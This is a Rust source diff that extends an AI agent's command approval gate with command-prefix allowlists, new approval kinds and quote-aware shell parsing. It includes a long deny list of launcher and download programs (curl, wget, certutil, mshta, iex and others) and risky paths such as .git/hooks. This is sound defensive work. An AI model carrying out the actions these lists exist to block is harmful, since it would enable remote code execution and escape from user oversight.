@@ -8,7 +8,7 @@ use std::sync::{Arc, Mutex};
 use std::time::{Duration, Instant};
 use tokio::sync::oneshot;
 
-pub const DEFAULT_PARK_AFTER: Duration = Duration::from_secs(50);
+pub const DEFAULT_PARK_AFTER: Duration = Duration::from_secs(45);
 pub const DEFAULT_REMIND_AFTER: Duration = Duration::from_secs(600);
 pub const DEFAULT_PASS_TTL: Duration = Duration::from_secs(600);
 
@@ -21,6 +21,8 @@ pub enum ApprovalKind {
     Move,
     Command(RiskLevel),
     PhoneSensitive(String),
+    OAuthPairing,
+    WindowScreenshot,
 }
 
 impl Default for ApprovalKind {
@@ -72,6 +74,8 @@ pub struct ApprovalRequest {
     pub detail: String,
     pub diff_preview: Option<String>,
     pub allow_session_grant: bool,
+    #[serde(default)]
+    pub allow_similar_prefix: Option<String>,
     pub editable_command: Option<String>,
     pub ai_reason: Option<String>,
     pub verified_facts: VerifiedApprovalFacts,
@@ -127,6 +131,7 @@ struct GateInner {
     pending_order: VecDeque<String>,
     session_grants: HashSet<SessionGrantKey>,
     trusted_workspaces: HashSet<String>,
+    allowed_command_prefixes: HashMap<String, HashSet<String>>,
     // (workspace_id, normalized_target_path) -> valid chunk_token
     binary_chunks: HashMap<(String, String), String>,
     one_time_passes: HashMap<ApprovalFingerprint, OneTimePass>,
@@ -181,6 +186,7 @@ impl ApprovalGate {
                 pending_order: VecDeque::new(),
                 session_grants: HashSet::new(),
                 trusted_workspaces: HashSet::new(),
+                allowed_command_prefixes: HashMap::new(),
                 binary_chunks: HashMap::new(),
                 one_time_passes: HashMap::new(),
                 reminder_sink: None,
@@ -234,8 +240,30 @@ impl ApprovalGate {
 
     pub async fn request_with_target(
         &self,
+        req: ApprovalRequest,
+        target_path: Option<PathBuf>,
+        sink: &(dyn Fn(&ApprovalRequest) + Send + Sync),
+    ) -> ApprovalDecision {
+        self.request_inner(req, target_path, self.park_after, false, sink)
+            .await
+    }
+
+    pub async fn request_no_park(
+        &self,
+        req: ApprovalRequest,
+        timeout: Duration,
+        sink: &(dyn Fn(&ApprovalRequest) + Send + Sync),
+    ) -> ApprovalDecision {
+        self.request_inner(req, None, timeout.max(Duration::from_millis(1)), true, sink)
+            .await
+    }
+
+    async fn request_inner(
+        &self,
         mut req: ApprovalRequest,
         target_path: Option<PathBuf>,
+        wait_timeout: Duration,
+        force_no_park: bool,
         sink: &(dyn Fn(&ApprovalRequest) + Send + Sync),
     ) -> ApprovalDecision {
         if self.kill_switched.load(Ordering::SeqCst) {
@@ -243,9 +271,21 @@ impl ApprovalGate {
         }
 
         let hard_redline = Self::is_hard_redline(&req.kind, target_path.as_deref());
-        let never_session_grant = hard_redline;
-        if never_session_grant {
+        let no_park = force_no_park || matches!(req.kind, ApprovalKind::OAuthPairing);
+        if hard_redline {
             req.allow_session_grant = false;
+            req.allow_similar_prefix = None;
+        }
+        if matches!(
+            req.kind,
+            ApprovalKind::OAuthPairing | ApprovalKind::WindowScreenshot
+        ) {
+            req.fingerprint = None;
+        }
+        if !hard_redline && matches!(req.kind, ApprovalKind::Command(RiskLevel::Yellow)) {
+            req.allow_similar_prefix = extract_safe_command_prefix_from_facts(&req.verified_facts);
+        } else if !matches!(req.kind, ApprovalKind::Command(RiskLevel::Yellow)) {
+            req.allow_similar_prefix = None;
         }
 
         let (tx, rx) = oneshot::channel();
@@ -258,32 +298,46 @@ impl ApprovalGate {
             let now = Instant::now();
             guard.one_time_passes.retain(|_, p| p.expires_at > now);
 
-            if let Some(ref fp) = req.fingerprint {
-                if let Some(pass) = guard.one_time_passes.remove(fp) {
-                    if let Some(edited) = pass.edited_command {
-                        return ApprovalDecision::ApprovedEdited {
-                            edited_command: edited,
-                        };
-                    }
-                    if !hard_redline && matches!(req.kind, ApprovalKind::BinaryWrite { .. }) {
-                        let tok = generate_mcp_token_192bit();
-                        if let Some(ref p) = target_path {
-                            let key = (req.workspace_id.clone(), normalize_key_path(p));
-                            guard.binary_chunks.insert(key, tok.clone());
+            if !hard_redline {
+                if let Some(ref fp) = req.fingerprint {
+                    if let Some(pass) = guard.one_time_passes.remove(fp) {
+                        if let Some(edited) = pass.edited_command {
+                            return ApprovalDecision::ApprovedEdited {
+                                edited_command: edited,
+                            };
                         }
-                        return ApprovalDecision::ApprovedSession {
-                            chunk_token: Some(tok),
-                        };
+                        if matches!(req.kind, ApprovalKind::BinaryWrite { .. }) {
+                            let tok = generate_mcp_token_192bit();
+                            if let Some(ref p) = target_path {
+                                let key = (req.workspace_id.clone(), normalize_key_path(p));
+                                guard.binary_chunks.insert(key, tok.clone());
+                            }
+                            return ApprovalDecision::ApprovedSession {
+                                chunk_token: Some(tok),
+                            };
+                        }
+                        return ApprovalDecision::ApprovedOnce;
                     }
-                    return ApprovalDecision::ApprovedOnce;
                 }
             }
 
-            let ws_trusted = !hard_redline && guard.trusted_workspaces.contains(&req.workspace_id);
-            let kind_granted = !never_session_grant
+            let blocked_by_interpreter = is_interpreter_or_high_risk_launcher(&req);
+            let ws_trusted = !hard_redline
+                && !blocked_by_interpreter
+                && guard.trusted_workspaces.contains(&req.workspace_id);
+            let kind_granted = !hard_redline
+                && !blocked_by_interpreter
                 && Self::session_grant_key(&req.workspace_id, &req.kind)
                     .is_some_and(|k| guard.session_grants.contains(&k));
-            if ws_trusted || kind_granted {
+            let prefix_granted = !hard_redline
+                && matches!(req.kind, ApprovalKind::Command(RiskLevel::Yellow))
+                && req.allow_similar_prefix.as_ref().is_some_and(|pfx| {
+                    guard
+                        .allowed_command_prefixes
+                        .get(&req.workspace_id)
+                        .is_some_and(|set| set.contains(pfx))
+                });
+            if ws_trusted || kind_granted || prefix_granted {
                 let chunk_token = if matches!(req.kind, ApprovalKind::BinaryWrite { .. }) {
                     let tok = generate_mcp_token_192bit();
                     if let Some(ref p) = target_path {
@@ -297,13 +351,20 @@ impl ApprovalGate {
                 return ApprovalDecision::ApprovedSession { chunk_token };
             }
 
-            let existing_id = req.fingerprint.as_ref().and_then(|fp| {
-                guard
-                    .pending
-                    .iter()
-                    .find(|(_, e)| e.fingerprint_matches(fp) && (!matches!(req.kind, ApprovalKind::PhoneSensitive(_)) || e.parked))
-                    .map(|(id, _)| id.clone())
-            });
+            let existing_id = if no_park {
+                None
+            } else {
+                req.fingerprint.as_ref().and_then(|fp| {
+                    guard
+                        .pending
+                        .iter()
+                        .find(|(_, e)| {
+                            e.fingerprint_matches(fp)
+                                && (!matches!(req.kind, ApprovalKind::PhoneSensitive(_)) || e.parked)
+                        })
+                        .map(|(id, _)| id.clone())
+                })
+            };
 
             if let Some(eid) = existing_id {
                 if let Some(entry) = guard.pending.get_mut(&eid) {
@@ -334,7 +395,7 @@ impl ApprovalGate {
 
         if is_new_entry {
             sink(&req);
-            if tokio::runtime::Handle::try_current().is_ok() {
+            if !no_park && tokio::runtime::Handle::try_current().is_ok() {
                 let gate_rem = self.clone();
                 let req_id_rem = wait_id.clone();
                 let remind_after = self.remind_after;
@@ -345,12 +406,17 @@ impl ApprovalGate {
             }
         }
 
-        let wait_res = tokio::time::timeout(self.park_after, rx).await;
+        let wait_res = tokio::time::timeout(wait_timeout, rx).await;
         match wait_res {
             Ok(Ok(decision)) => decision,
             Ok(Err(_)) => ApprovalDecision::Denied,
             Err(_) => {
                 let mut guard = self.inner.lock().unwrap_or_else(|p| p.into_inner());
+                if no_park {
+                    guard.pending_order.retain(|id| id != &wait_id);
+                    guard.pending.remove(&wait_id);
+                    return ApprovalDecision::Denied;
+                }
                 if let Some(entry) = guard.pending.get_mut(&wait_id) {
                     entry.txs.retain(|tx| !tx.is_closed());
                     if entry.txs.is_empty() {
@@ -390,6 +456,28 @@ impl ApprovalGate {
         trust_workspace: bool,
         edited_command: Option<String>,
     ) -> bool {
+        self.resolve_with_prefix(
+            id,
+            approved,
+            remember_session,
+            trust_workspace,
+            None,
+            edited_command,
+        )
+    }
+
+    /// Resolves a pending approval with optional per-kind session grant, workspace-wide
+    /// trust (non-command files/deletes/moves), or safe two-word command prefix grant.
+    /// Hard redlines, interpreters/high-risk launchers, and edited commands are never whitelisted.
+    pub fn resolve_with_prefix(
+        &self,
+        id: &str,
+        approved: bool,
+        remember_session: bool,
+        trust_workspace: bool,
+        allow_similar_prefix: Option<String>,
+        edited_command: Option<String>,
+    ) -> bool {
         let mut guard = self.inner.lock().unwrap_or_else(|p| p.into_inner());
         guard.pending_order.retain(|item| item != id);
         let Some(mut entry) = guard.pending.remove(id) else {
@@ -406,23 +494,55 @@ impl ApprovalGate {
         let cleaned_edit = edited_command
             .map(|s| s.trim().to_string())
             .filter(|s| !s.is_empty());
+        let never_auto = Self::is_hard_redline(&entry.kind, entry.target_path.as_deref());
 
         let mut cascade_ws: Option<String> = None;
         let decision = if !approved {
             ApprovalDecision::Denied
         } else if let (ApprovalKind::Command(_), Some(cmd)) = (&entry.kind, cleaned_edit) {
+            // Edited commands NEVER grant workspace trust, session grants, or prefix allowlists.
             ApprovalDecision::ApprovedEdited {
                 edited_command: cmd,
             }
         } else {
-            let never_auto = Self::is_hard_redline(&entry.kind, entry.target_path.as_deref());
-            let can_remember = remember_session && entry.allow_session_grant && !never_auto;
-            // Remember-session only trusts the specific operation kind; full workspace trust requires explicit confirmation.
-            let can_trust_ws =
-                trust_workspace && !Self::is_never_auto_trusted(&entry.kind) && !never_auto;
+            let requested_prefix = allow_similar_prefix
+                .as_deref()
+                .map(str::trim)
+                .filter(|s| !s.is_empty());
+            let verified_prefix = if requested_prefix.is_some()
+                && !never_auto
+                && matches!(entry.kind, ApprovalKind::Command(RiskLevel::Yellow))
+            {
+                // Strictly derive from backend-verified raw_command; NEVER from editable_command or caller string.
+                extract_safe_command_prefix_from_facts(&entry.request.verified_facts)
+            } else {
+                None
+            };
+            let blocked_by_interpreter = is_interpreter_or_high_risk_launcher(&entry.request);
+            // Defense-in-depth: allow_similar_prefix resolutions must NEVER insert YellowCommand into session_grants,
+            // even if a caller passes `remember_session = true`.
+            let allow_similar_only = requested_prefix.is_some() || verified_prefix.is_some();
+            let can_remember = remember_session
+                && entry.allow_session_grant
+                && !never_auto
+                && !blocked_by_interpreter
+                && !(allow_similar_only && matches!(entry.kind, ApprovalKind::Command(_)));
+            // Command popups never fall back to whole-workspace trust.
+            let can_trust_ws = trust_workspace
+                && !Self::is_never_auto_trusted(&entry.kind)
+                && !never_auto
+                && !matches!(entry.kind, ApprovalKind::Command(_));
 
             if can_trust_ws {
                 guard.trusted_workspaces.insert(entry.workspace_id.clone());
+                cascade_ws = Some(entry.workspace_id.clone());
+            }
+            if let Some(ref safe_pfx) = verified_prefix {
+                guard
+                    .allowed_command_prefixes
+                    .entry(entry.workspace_id.clone())
+                    .or_default()
+                    .insert(safe_pfx.clone());
                 cascade_ws = Some(entry.workspace_id.clone());
             }
 
@@ -443,8 +563,8 @@ impl ApprovalGate {
                         chunk_token: Some(tok),
                     }
                 }
-                _ if can_trust_ws || can_remember => {
-                    if can_remember {
+                _ if can_trust_ws || can_remember || verified_prefix.is_some() => {
+                    if can_remember && verified_prefix.is_none() {
                         if let Some(gk) = Self::session_grant_key(&entry.workspace_id, &entry.kind) {
                             guard.session_grants.insert(gk);
                         }
@@ -463,7 +583,7 @@ impl ApprovalGate {
             }
         }
         let send_failed_or_parked = !delivered_any;
-        if approved && (entry.parked || send_failed_or_parked) {
+        if approved && !never_auto && (entry.parked || send_failed_or_parked) {
             if let Some(fp) = entry.request.fingerprint.clone() {
                 let edited_cmd = match &decision {
                     ApprovalDecision::ApprovedEdited { edited_command } => {
@@ -516,6 +636,68 @@ impl ApprovalGate {
         guard.trusted_workspaces.contains(workspace_id)
     }
 
+    pub fn sync_workspace_policies(
+        &self,
+        policies: &HashMap<String, crate::config::WorkspaceSafetyPolicy>,
+    ) {
+        let mut guard = self.inner.lock().unwrap_or_else(|p| p.into_inner());
+        guard.trusted_workspaces.clear();
+        guard.allowed_command_prefixes.clear();
+        if self.kill_switched.load(Ordering::SeqCst) {
+            return;
+        }
+        let mut changed_ws = Vec::new();
+        for (ws_id, pol) in policies {
+            if pol.read_only {
+                continue;
+            }
+            if pol.trusted_auto_approve {
+                guard.trusted_workspaces.insert(ws_id.clone());
+                changed_ws.push(ws_id.clone());
+            }
+            let safe_set: HashSet<String> = pol
+                .allowed_command_prefixes
+                .iter()
+                .filter_map(|raw| extract_safe_command_prefix(raw))
+                .collect();
+            if !safe_set.is_empty() {
+                guard.allowed_command_prefixes.insert(ws_id.clone(), safe_set);
+                changed_ws.push(ws_id.clone());
+            }
+        }
+        for ws_id in changed_ws {
+            Self::drain_auto_approved_pending(&mut guard, &ws_id);
+        }
+    }
+
+    pub fn revoke_command_prefix(&self, ws_id: &str, prefix: &str) -> bool {
+        let norm = extract_safe_command_prefix(prefix)
+            .unwrap_or_else(|| prefix.trim().to_ascii_lowercase());
+        if norm.is_empty() {
+            return false;
+        }
+        let mut guard = self.inner.lock().unwrap_or_else(|p| p.into_inner());
+        let Some(set) = guard.allowed_command_prefixes.get_mut(ws_id) else {
+            return false;
+        };
+        let removed = set.remove(&norm);
+        if set.is_empty() {
+            guard.allowed_command_prefixes.remove(ws_id);
+        }
+        removed
+    }
+
+    pub fn list_allowed_command_prefixes(&self, ws_id: &str) -> Vec<String> {
+        let guard = self.inner.lock().unwrap_or_else(|p| p.into_inner());
+        let mut list: Vec<String> = guard
+            .allowed_command_prefixes
+            .get(ws_id)
+            .map(|s| s.iter().cloned().collect())
+            .unwrap_or_default();
+        list.sort();
+        list
+    }
+
     fn drain_auto_approved_pending(guard: &mut GateInner, workspace_id: &str) {
         let ws_trusted = guard.trusted_workspaces.contains(workspace_id);
         let ready_ids: Vec<String> = guard
@@ -527,10 +709,20 @@ impl ApprovalGate {
                 {
                     return None;
                 }
-                let granted = ws_trusted
-                    || (!Self::is_never_auto_trusted(&entry.kind)
-                        && Self::session_grant_key(&entry.workspace_id, &entry.kind)
-                            .is_some_and(|k| guard.session_grants.contains(&k)));
+                let blocked_by_interpreter = is_interpreter_or_high_risk_launcher(&entry.request);
+                let prefix_ok = matches!(entry.kind, ApprovalKind::Command(RiskLevel::Yellow))
+                    && entry.request.allow_similar_prefix.as_ref().is_some_and(|pfx| {
+                        guard
+                            .allowed_command_prefixes
+                            .get(&entry.workspace_id)
+                            .is_some_and(|set| set.contains(pfx))
+                    });
+                let granted = (!blocked_by_interpreter
+                    && (ws_trusted
+                        || (!Self::is_never_auto_trusted(&entry.kind)
+                            && Self::session_grant_key(&entry.workspace_id, &entry.kind)
+                                .is_some_and(|k| guard.session_grants.contains(&k)))))
+                    || prefix_ok;
                 granted.then(|| id.clone())
             })
             .collect();
@@ -595,6 +787,7 @@ impl ApprovalGate {
         let mut guard = self.inner.lock().unwrap_or_else(|p| p.into_inner());
         guard.session_grants.clear();
         guard.trusted_workspaces.clear();
+        guard.allowed_command_prefixes.clear();
         guard.binary_chunks.clear();
         guard.one_time_passes.clear();
     }
@@ -604,6 +797,7 @@ impl ApprovalGate {
         let mut guard = self.inner.lock().unwrap_or_else(|p| p.into_inner());
         guard.session_grants.clear();
         guard.trusted_workspaces.clear();
+        guard.allowed_command_prefixes.clear();
         guard.binary_chunks.clear();
         guard.one_time_passes.clear();
         guard.pending_order.clear();
@@ -628,6 +822,25 @@ impl ApprovalGate {
         guard.pending.len()
     }
 
+    pub fn list_pending_requests(&self) -> Vec<ApprovalRequest> {
+        let guard = self.inner.lock().unwrap_or_else(|p| p.into_inner());
+        let mut out = Vec::with_capacity(guard.pending.len());
+        let mut seen = HashSet::new();
+        for id in &guard.pending_order {
+            if let Some(entry) = guard.pending.get(id) {
+                if seen.insert(id.clone()) {
+                    out.push(entry.request.clone());
+                }
+            }
+        }
+        for (id, entry) in &guard.pending {
+            if seen.insert(id.clone()) {
+                out.push(entry.request.clone());
+            }
+        }
+        out
+    }
+
     pub fn next_pending_request(&self) -> Option<ApprovalRequest> {
         let mut guard = self.inner.lock().unwrap_or_else(|p| p.into_inner());
         while let Some(front_id) = guard.pending_order.front() {
@@ -637,6 +850,26 @@ impl ApprovalGate {
             guard.pending_order.pop_front();
         }
         guard.pending.values().next().map(|e| e.request.clone())
+    }
+
+    pub fn deny_pending_for_workspace(&self, ws_id: &str) -> usize {
+        let mut guard = self.inner.lock().unwrap_or_else(|p| p.into_inner());
+        let target_ids: Vec<String> = guard
+            .pending
+            .iter()
+            .filter_map(|(id, entry)| (entry.workspace_id == ws_id).then(|| id.clone()))
+            .collect();
+        let mut count = 0usize;
+        for id in target_ids {
+            guard.pending_order.retain(|x| x != &id);
+            if let Some(mut entry) = guard.pending.remove(&id) {
+                count += 1;
+                for tx in entry.txs.drain(..) {
+                    let _ = tx.send(ApprovalDecision::Denied);
+                }
+            }
+        }
+        count
     }
 
     pub fn deny_all_pending(&self) -> usize {
@@ -690,19 +923,47 @@ impl ApprovalGate {
     fn is_never_auto_trusted(kind: &ApprovalKind) -> bool {
         matches!(
             kind,
-            ApprovalKind::Command(RiskLevel::Red) | ApprovalKind::ScriptWrite | ApprovalKind::PhoneSensitive(_)
+            ApprovalKind::Command(RiskLevel::Red)
+                | ApprovalKind::ScriptWrite
+                | ApprovalKind::PhoneSensitive(_)
+                | ApprovalKind::OAuthPairing
+                | ApprovalKind::WindowScreenshot
         )
     }
 
     pub(crate) fn protected_binary_path(path: &Path) -> bool {
         use crate::security::path_guard::PathGuard;
         PathGuard::is_executable_script_or_hook(path)
-            || path.ancestors().filter_map(Path::file_name).any(|part| PathGuard::is_lingo_config(Path::new(part)))
+            || path
+                .ancestors()
+                .filter_map(Path::file_name)
+                .any(|part| PathGuard::is_lingo_config(Path::new(part)))
     }
 
     fn is_hard_redline(kind: &ApprovalKind, target_path: Option<&Path>) -> bool {
-        Self::is_never_auto_trusted(kind) || (matches!(kind, ApprovalKind::BinaryWrite { .. })
-            && target_path.is_some_and(Self::protected_binary_path))
+        Self::is_never_auto_trusted(kind)
+            || (matches!(kind, ApprovalKind::BinaryWrite { .. })
+                && target_path.is_some_and(Self::protected_binary_path))
+    }
+
+    pub fn is_hard_redline_request(req: &ApprovalRequest) -> bool {
+        if Self::is_never_auto_trusted(&req.kind) {
+            return true;
+        }
+        if matches!(req.kind, ApprovalKind::BinaryWrite { .. }) {
+            if !req.detail.is_empty() && Self::protected_binary_path(Path::new(&req.detail)) {
+                return true;
+            }
+            if req
+                .verified_facts
+                .files_preview
+                .iter()
+                .any(|f| Self::protected_binary_path(Path::new(f)))
+            {
+                return true;
+            }
+        }
+        false
     }
 
     fn session_grant_key(workspace_id: &str, kind: &ApprovalKind) -> Option<SessionGrantKey> {
@@ -719,6 +980,870 @@ impl ApprovalGate {
             _ => None,
         }
     }
+}
+
+fn strip_token_quotes(raw: &str) -> String {
+    raw.trim()
+        .chars()
+        .filter(|&c| c != '"' && c != '\'')
+        .collect()
+}
+
+fn normalize_cmd_program_token(raw: &str) -> String {
+    let unquoted = strip_token_quotes(raw);
+    let leaf = unquoted
+        .rsplit(['/', '\\'])
+        .next()
+        .unwrap_or(&unquoted)
+        .trim();
+    let lower = leaf.to_ascii_lowercase();
+    let mut s = lower.as_str();
+    for ext in [".exe", ".cmd", ".bat", ".ps1", ".sh", ".com"] {
+        if let Some(stripped) = s.strip_suffix(ext) {
+            s = stripped;
+            break;
+        }
+    }
+    s.to_string()
+}
+
+struct TokenizedSegment {
+    tokens: Vec<String>,
+    token_has_unprotected_dollar: Vec<bool>,
+    has_unclosed_quote: bool,
+    first_token_quote_switches: usize,
+}
+
+fn split_command_tokens_quote_aware(seg: &str) -> TokenizedSegment {
+    let mut tokens = Vec::new();
+    let mut token_has_unprotected_dollar = Vec::new();
+    let mut cur = String::new();
+    let mut cur_has_unprotected_dollar = false;
+    let mut quote: Option<char> = None;
+    let mut quote_switches_in_cur = 0usize;
+    let mut first_token_quote_switches = 0usize;
+
+    for ch in seg.chars() {
+        match quote {
+            Some(q) if ch == q => {
+                quote = None;
+                quote_switches_in_cur += 1;
+            }
+            Some(q) => {
+                if q != '\'' && ch == '$' {
+                    cur_has_unprotected_dollar = true;
+                }
+                cur.push(ch);
+            }
+            None if ch == '"' || ch == '\'' => {
+                quote = Some(ch);
+                quote_switches_in_cur += 1;
+            }
+            None if ch.is_whitespace() => {
+                if !cur.trim().is_empty() {
+                    if tokens.is_empty() {
+                        first_token_quote_switches = quote_switches_in_cur;
+                    }
+                    tokens.push(std::mem::take(&mut cur));
+                    token_has_unprotected_dollar.push(cur_has_unprotected_dollar);
+                } else {
+                    cur.clear();
+                }
+                cur_has_unprotected_dollar = false;
+                quote_switches_in_cur = 0;
+            }
+            None => {
+                if ch == '$' {
+                    cur_has_unprotected_dollar = true;
+                }
+                cur.push(ch);
+            }
+        }
+    }
+    if !cur.trim().is_empty() {
+        if tokens.is_empty() {
+            first_token_quote_switches = quote_switches_in_cur;
+        }
+        tokens.push(cur);
+        token_has_unprotected_dollar.push(cur_has_unprotected_dollar);
+    }
+
+    TokenizedSegment {
+        tokens,
+        token_has_unprotected_dollar,
+        has_unclosed_quote: quote.is_some(),
+        first_token_quote_switches,
+    }
+}
+
+fn is_valid_windows_path_with_backslash(raw: &str) -> bool {
+    let bytes = raw.as_bytes();
+    let has_win_prefix = (bytes.len() >= 3
+        && bytes[0].is_ascii_alphabetic()
+        && bytes[1] == b':'
+        && bytes[2] == b'\\')
+        || raw.starts_with("\\\\")
+        || raw.starts_with(".\\")
+        || raw.starts_with("..\\");
+    let lower = raw.to_ascii_lowercase();
+    let has_bin_ext = [".exe", ".cmd", ".com"]
+        .iter()
+        .any(|ext| lower.ends_with(ext));
+    has_win_prefix && has_bin_ext
+}
+
+fn is_allowed_pkg_manager_cmd_shim(raw: &str) -> bool {
+    let trimmed = raw.trim();
+    if !trimmed.to_ascii_lowercase().ends_with(".cmd") {
+        return false;
+    }
+    if trimmed.contains(['/', '\\']) {
+        let bytes = trimmed.as_bytes();
+        let is_local_drive_abs = bytes.len() >= 3
+            && bytes[0].is_ascii_alphabetic()
+            && bytes[1] == b':'
+            && matches!(bytes[2], b'\\' | b'/')
+            && !trimmed.contains("..");
+        if !is_local_drive_abs {
+            return false;
+        }
+    }
+    matches!(
+        normalize_cmd_program_token(trimmed).as_str(),
+        "npm" | "pnpm" | "yarn"
+    )
+}
+
+fn has_direct_script_extension(raw: &str) -> bool {
+    let lower = raw.trim().to_ascii_lowercase();
+    if lower.ends_with(".cmd") {
+        return !is_allowed_pkg_manager_cmd_shim(raw);
+    }
+    [
+        ".ps1", ".psm1", ".psd1", ".sh", ".bash", ".zsh", ".bat", ".vbs", ".vbe", ".wsf", ".wsh",
+        ".hta", ".py", ".pyw", ".pyz", ".pyzw", ".rb", ".pl", ".js", ".mjs", ".cjs", ".jse", ".ts",
+        ".mts", ".cts",
+    ]
+    .iter()
+    .any(|ext| lower.ends_with(ext))
+}
+
+fn has_unquoted_shell_meta_ps(s: &str) -> bool {
+    let mut quote: Option<char> = None;
+    let mut prev_colon = false;
+    for ch in s.chars() {
+        match quote {
+            Some(q) if ch == q => {
+                quote = None;
+                prev_colon = false;
+            }
+            Some(q) => {
+                if (q == '"' && matches!(ch, '$' | '`' | '\u{201C}'..='\u{201F}'))
+                    || (q == '\'' && matches!(ch, '\u{2018}'..='\u{201B}'))
+                {
+                    return true;
+                }
+            }
+            None if ch == '"' || ch == '\'' => {
+                quote = Some(ch);
+                prev_colon = false;
+            }
+            None => {
+                if matches!(
+                    ch,
+                    '(' | ')'
+                        | '{'
+                        | '}'
+                        | '['
+                        | ']'
+                        | '$'
+                        | '`'
+                        | '>'
+                        | '<'
+                        | '\u{2018}'..='\u{201F}'
+                ) {
+                    return true;
+                }
+                if ch == ':' {
+                    if prev_colon {
+                        return true;
+                    }
+                    prev_colon = true;
+                } else {
+                    prev_colon = false;
+                }
+            }
+        }
+    }
+    quote.is_some()
+}
+
+fn has_unquoted_shell_meta_posix(s: &str) -> bool {
+    let mut quote: Option<char> = None;
+    let mut escaped = false;
+    let mut prev_colon = false;
+    for ch in s.chars() {
+        if escaped {
+            escaped = false;
+            prev_colon = false;
+            continue;
+        }
+        match quote {
+            Some('\'') => {
+                if ch == '\'' {
+                    quote = None;
+                    prev_colon = false;
+                }
+            }
+            Some('"') => {
+                if ch == '\\' {
+                    escaped = true;
+                } else if ch == '"' {
+                    quote = None;
+                    prev_colon = false;
+                } else if matches!(ch, '$' | '`') {
+                    return true;
+                }
+            }
+            Some(_) => {}
+            None if ch == '\\' => {
+                escaped = true;
+                prev_colon = false;
+            }
+            None if ch == '"' || ch == '\'' => {
+                quote = Some(ch);
+                prev_colon = false;
+            }
+            None => {
+                if matches!(ch, '(' | ')' | '{' | '}' | '[' | ']' | '$' | '`' | '>' | '<') {
+                    return true;
+                }
+                if ch == ':' {
+                    if prev_colon {
+                        return true;
+                    }
+                    prev_colon = true;
+                } else {
+                    prev_colon = false;
+                }
+            }
+        }
+    }
+    quote.is_some()
+}
+
+fn has_unquoted_shell_meta(s: &str) -> bool {
+    has_unquoted_shell_meta_ps(s) || has_unquoted_shell_meta_posix(s)
+}
+
+fn matches_versioned_program(w1: &str, base: &str) -> bool {
+    let Some(rest) = w1.strip_prefix(base) else {
+        return false;
+    };
+    if rest.is_empty() {
+        return true;
+    }
+    let first = rest.as_bytes()[0];
+    first.is_ascii_digit() || first == b'.' || first == b'-'
+}
+
+fn is_forbidden_program_name(w1: &str) -> bool {
+    if w1.is_empty() || w1.starts_with('!') {
+        return true;
+    }
+    if [
+        "python", "pythonw", "ruby", "perl", "php", "lua", "luajit", "node", "pwsh", "bash",
+        "zsh", "ash", "dash", "ksh", "tclsh", "wish", "pypy",
+    ]
+    .iter()
+    .any(|base| matches_versioned_program(w1, base))
+    {
+        return true;
+    }
+    matches!(
+        w1,
+        "."
+            | "source"
+            | "&"
+            | "call"
+            | "eval"
+            | "exec"
+            | "env"
+            | "xargs"
+            | "sudo"
+            | "su"
+            | "doas"
+            | "nohup"
+            | "timeout"
+            | "nice"
+            | "stdbuf"
+            | "command"
+            | "builtin"
+            | "wsl"
+            | "wslg"
+            | "time"
+            | "!"
+            | "if"
+            | "then"
+            | "else"
+            | "elif"
+            | "fi"
+            | "for"
+            | "while"
+            | "until"
+            | "do"
+            | "done"
+            | "case"
+            | "coproc"
+            | "alias"
+            | "ssh"
+            | "strace"
+            | "ltrace"
+            | "watch"
+            | "setsid"
+            | "ionice"
+            | "taskset"
+            | "add-type"
+            | "start-job"
+            | "sajb"
+            | "start-threadjob"
+            | "foreach-object"
+            | "foreach"
+            | "%"
+            | "?"
+            | "where-object"
+            | "sal"
+            | "set-alias"
+            | "new-alias"
+            | "nal"
+            | "ipmo"
+            | "import-module"
+            | "iwmi"
+            | "invoke-wmimethod"
+            | "icim"
+            | "invoke-cimmethod"
+            | "tee"
+            | "tee-object"
+            | "out-file"
+            | "set-content"
+            | "add-content"
+            | "sc"
+            | "ac"
+            | "new-item"
+            | "ni"
+            | "powershell"
+            | "cmd"
+            | "sh"
+            | "fish"
+            | "csh"
+            | "tcsh"
+            | "py"
+            | "pip"
+            | "pip3"
+            | "nodejs"
+            | "deno"
+            | "bun"
+            | "bunx"
+            | "tsx"
+            | "ts-node"
+            | "npx"
+            | "pnpx"
+            | "uvx"
+            | "pipx"
+            | "awk"
+            | "gawk"
+            | "sed"
+            | "find"
+            | "wscript"
+            | "cscript"
+            | "mshta"
+            | "rundll32"
+            | "regsvr32"
+            | "certutil"
+            | "bitsadmin"
+            | "conhost"
+            | "forfiles"
+            | "wmic"
+            | "pcalua"
+            | "schtasks"
+            | "osascript"
+            | "busybox"
+            | "expect"
+            | "unshare"
+            | "nsenter"
+            | "script"
+            | "rlwrap"
+            | "gdb"
+            | "lldb"
+            | "rsync"
+            | "curl"
+            | "wget"
+            | "iwr"
+            | "irm"
+            | "invoke-webrequest"
+            | "invoke-restmethod"
+            | "si"
+            | "set-item"
+            | "ipal"
+            | "import-alias"
+            | "invoke-expression"
+            | "iex"
+            | "start-process"
+            | "saps"
+            | "invoke-command"
+            | "icm"
+            | "invoke-item"
+            | "ii"
+            | "start"
+    )
+}
+
+fn is_file_copy_move_rename_program(w1: &str) -> bool {
+    matches!(
+        w1,
+        "cp" | "copy"
+            | "cpi"
+            | "copy-item"
+            | "mv"
+            | "move"
+            | "mi"
+            | "move-item"
+            | "ren"
+            | "rni"
+            | "rename-item"
+    )
+}
+
+fn is_high_risk_copy_move_arg(raw_arg: &str) -> bool {
+    let stripped = strip_token_quotes(raw_arg).replace('^', "");
+    let trimmed = stripped.trim();
+    if trimmed.is_empty() {
+        return false;
+    }
+    if trimmed.starts_with('/')
+        || trimmed.starts_with('\\')
+        || trimmed.starts_with('~')
+        || trimmed.contains(':')
+    {
+        return true;
+    }
+    let lower = trimmed.to_ascii_lowercase();
+    let norm_slash = lower.replace('\\', "/");
+    if norm_slash.contains("..") {
+        return true;
+    }
+    if norm_slash.contains(".git/hooks")
+        || norm_slash.contains(".lingoignore")
+        || norm_slash == ".lingo"
+        || norm_slash.starts_with(".lingo/")
+        || norm_slash.contains("/.lingo/")
+    {
+        return true;
+    }
+    let ext_target = norm_slash.trim_end_matches(['.', ' ']);
+    const HIGH_RISK_EXTS: &[&str] = &[
+        ".ps1", ".bat", ".cmd", ".sh", ".bash", ".zsh", ".hta", ".py", ".pyw", ".pyz", ".pyzw",
+        ".js", ".mjs", ".cjs", ".jse", ".ts", ".mts", ".cts", ".vbs", ".vbe", ".wsf", ".wsh",
+        ".psm1", ".psd1", ".rb", ".pl", ".php", ".lua", ".exe", ".dll", ".com", ".msi", ".scr",
+        ".pif",
+    ];
+    HIGH_RISK_EXTS
+        .iter()
+        .any(|ext| norm_slash.ends_with(ext) || ext_target.ends_with(ext))
+}
+
